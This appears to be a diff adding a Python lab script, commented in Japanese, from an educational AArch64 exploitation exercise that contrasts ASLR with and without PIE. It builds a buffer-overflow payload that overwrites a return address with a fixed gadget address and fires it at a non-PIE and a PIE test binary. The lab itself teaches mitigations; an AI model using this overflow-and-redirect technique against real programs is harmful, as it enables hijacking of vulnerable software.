@@ -1,0 +1,49 @@
+"""ASLR 有効。それでも No PIE なら固定アドレスで届く（PIE との対照つき）（Lv2）。"""
+
+from .common import *  # noqa: F401,F403
+
+
+from .expect import run_simple
+
+def run_level2_contrast() -> bool:
+    """ASLR が何に効くのかを、PIE の有無だけで切り分ける。
+
+    hello_aarch64 は No PIE なので、ASLR が有効でも .text のアドレスは固定。
+    同じペイロードを PIE 版（hello_aarch64_pie）に撃つと、ベースが毎回変わるので届かない。
+    """
+    fixed = ELF("./hello_aarch64", checksec=False).symbols["gadget_exec_cmd"]
+    payload = b"A" * OFFSET + p64(fixed)
+    log.info(f"固定アドレス {fixed:#x} を両方に撃つ")
+
+    def shoot(binary, tries=1):
+        """固定アドレスを1回撃つ。qemu 越しは遅いので、タイムアウト殺し（-9）はやり直す。"""
+        st, out = None, b""
+        for _ in range(tries):
+            io = process(binary, aslr=True)
+            io.sendline(payload)
+            io.shutdown("send")
+            out = io.recvall(timeout=10).decode(errors="replace")
+            st = io.poll()
+            io.close()
+            if st != -9:            # -9 は pwntools のタイムアウト殺し。判定に使わない
+                break
+        return st, out
+
+    st, out = shoot("./hello_aarch64")
+    ok_no_pie = "PWNED_AARCH64" in out
+    log.info(f"no-pie: exit={st} 乗っ取り={'成功' if ok_no_pie else '失敗'}")
+
+    # 固定アドレスは PIE ベースと無関係なので SIGSEGV で死ぬ。qemu 越しの遅さで
+    # -9（タイムアウト）になることがあるため、最大3回まで試す。
+    st, out = shoot("./hello_aarch64_pie", tries=3)
+    ok_pie = st == -11
+    log.info(f"pie: exit={st} 乗っ取り={'成功' if 'PWNED_AARCH64' in out else '失敗'}")
+    results = {"no-pie": ok_no_pie, "pie": ok_pie}
+
+    log.info("Lv2 対照: ASLR 有効でも No PIE なら固定アドレスで届く。PIE なら届かない")
+    return results["no-pie"] and results["pie"]
+
+
+def run() -> bool:
+    """本体（固定アドレスが届くか）と対照（PIE/NX）の両方を見る。"""
+    return run_simple(2) and run_level2_contrast()
